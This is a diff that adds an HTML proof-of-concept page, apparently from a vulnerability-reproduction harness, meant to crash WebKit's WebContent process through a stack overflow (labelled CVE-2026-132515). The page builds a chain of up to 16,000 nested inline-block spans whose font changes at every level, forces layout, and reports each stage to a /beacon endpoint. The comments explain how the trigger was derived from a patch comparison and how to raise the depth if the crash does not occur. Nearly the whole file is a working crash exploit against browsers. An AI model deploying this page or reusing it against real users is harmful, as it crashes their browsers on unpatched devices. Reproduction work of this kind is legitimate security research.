@@ -1,0 +1,122 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<!--
+  CRASH PAGE — CVE-2026-132515 (bz=328534)
+  WebKit stack overflow, fixed "with improved input validation" in iOS 27.3,
+  open on 24B156.  Classification + evidence: cve/c1-classification.md
+
+  Trigger shape (from the 27.2 -> 27.3 WebCore.md fix-site delta):
+    + WebCore::maximumNestedInlineFormattingContextCount          (depth counter)
+    + WebCore::isNestedInlineBoxWithDifferentFontCascadeFromParent (cascade guard)
+  => recursion through nested inline formatting contexts whose font cascade
+     differs from the parent.  This page builds exactly that: a chain of
+     display:inline-block spans, each level with a different font cascade,
+     then forces one synchronous layout pass.  Layout is a non-JIT path.
+
+  Determinism (spec §7): no setTimeout, no requestAnimationFrame, no network
+  beyond the beacons.  The detached-fragment build performs no layout and is
+  NOT the trigger; the pre-beacon fires immediately before attach+layout, so a
+  WebContent death right after it is attributable to this CVE.
+-->
+<title>crash: CVE-2026-132515</title>
+<style>
+  body{margin:0;padding:14px;background:#101418;color:#d7e0ea;
+       font:13px/1.5 ui-monospace,SFMono-Regular,Menlo,monospace}
+  #cve{font-size:15px;font-weight:700;color:#ffb454}
+  #state{display:inline-block;margin-top:6px;padding:2px 8px;
+         border:1px solid #3a4a5c;border-radius:4px;color:#8fd3ff}
+  #log{white-space:pre-wrap;margin-top:10px;color:#9fb2c6}
+</style>
+</head>
+<body data-cve="CVE-2026-132515">
+<div id="cve">CVE-2026-132515</div>
+<div id="state">init</div>
+<pre id="log"></pre>
+<script>
+(function () {
+  "use strict";
+  var cve = document.body.getAttribute("data-cve") || "unknown";
+  var logEl = document.getElementById("log");
+  function log(m) { try { logEl.textContent += m + "\n"; } catch (e) {} }
+  function state(s) { try { document.getElementById("state").textContent = s; } catch (e) {} }
+
+  // Proof-of-life: this page loaded inside the sheet's WebContent.
+  try { new Image().src = "/beacon?stage=load&cve=" + encodeURIComponent(cve); } catch (e) {}
+
+  // Two deterministic depths in one load: if the pre-fix recursion guard sits
+  // above 6000 the first pass survives (post-beacon logs it) and the second
+  // pass raises the pressure.  Tuning knob: raise values if both survive.
+  var DEPTHS = [6000, 16000];
+  var FAMS = ["serif", "sans-serif", "monospace", "cursive", "fantasy"];
+
+  function buildChain(depth) {
+    // Detached fragment: constructing elements performs NO layout, so this
+    // phase cannot be the crash site — only the later layout pass can be.
+    var frag = document.createDocumentFragment();
+    var node = frag;
+    for (var i = 0; i < depth; i++) {
+      var s = document.createElement("span");
+      // inline-block => a fresh inline formatting context nested in the
+      // parent's; font differs from parent at every level so the 27.3
+      // cascade guard would trip per level.
+      s.style.display = "inline-block";
+      s.style.fontFamily = FAMS[i % FAMS.length];
+      s.style.fontSize = (8 + (i % 9)) + "px";
+      s.style.fontWeight = String(100 + 100 * (i % 9));
+      s.style.fontStyle = (i & 1) ? "italic" : "normal";
+      s.appendChild(document.createTextNode("x"));
+      node.appendChild(s);
+      node = s;
+    }
+    return frag;
+  }
+
+  for (var d = 0; d < DEPTHS.length; d++) {
+    var depth = DEPTHS[d];
+    state("building depth " + depth);
+    var frag;
+    try {
+      frag = buildChain(depth);
+      log("built chain depth=" + depth);
+    } catch (e) {
+      log("build threw at depth=" + depth + ": " + e);
+      continue;
+    }
+
+    // PRE-BEACON: immediately before the triggering operation.  A WebContent
+    // crash after this line with no post-beacon = AT6 for this CVE.
+    try {
+      new Image().src = "/beacon?stage=pre&cve=" + encodeURIComponent(cve) +
+                       "&note=" + encodeURIComponent("depth-" + depth);
+    } catch (e) {}
+
+    // TRIGGER: attach + synchronous layout.  Layout walks the nested inline
+    // formatting contexts recursively — the CVE-2026-132515 stack overflow.
+    try {
+      document.body.appendChild(frag);
+      var h = document.body.offsetHeight;                 // forces layout
+      var r = document.body.getBoundingClientRect();       // re-walk
+      log("layout survived at depth=" + depth + " (h=" + Math.round(h) + ")");
+      state("survived depth " + depth);
+    } catch (e) {
+      log("layout threw at depth=" + depth + ": " + e);
+      state("threw at depth " + depth);
+    }
+
+    // Only reachable if WebContent is still alive — tells the harness the
+    // depth needs raising.
+    try {
+      new Image().src = "/beacon?stage=post&cve=" + encodeURIComponent(cve) +
+                       "&note=" + encodeURIComponent("survived-depth-" + depth);
+    } catch (e) {}
+  }
+
+  state("no crash (raise DEPTHS)");
+  log("all depths survived — trigger threshold not reached");
+})();
+</script>
+</body>
+</html>
